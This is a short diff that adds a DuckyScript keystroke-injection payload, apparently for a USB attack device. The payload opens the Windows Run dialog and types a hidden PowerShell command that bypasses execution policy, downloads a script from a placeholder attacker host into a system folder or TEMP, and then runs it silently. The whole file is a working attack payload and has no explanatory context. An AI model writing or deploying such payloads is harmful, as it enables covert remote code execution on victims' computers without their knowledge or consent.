@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$d='C:\Windows\System32\spool\drivers\color';if(!(Test-Path $d)){$d=$env:TEMP};(New-Object
+STRING  Net.WebClient).DownloadFile('http://#IP#:#PORT#/s.ps1',$d+'\x.ps1');powershell -w hidden -ep
+STRING  bypass -File ($d+'\x.ps1')"
+ENTER
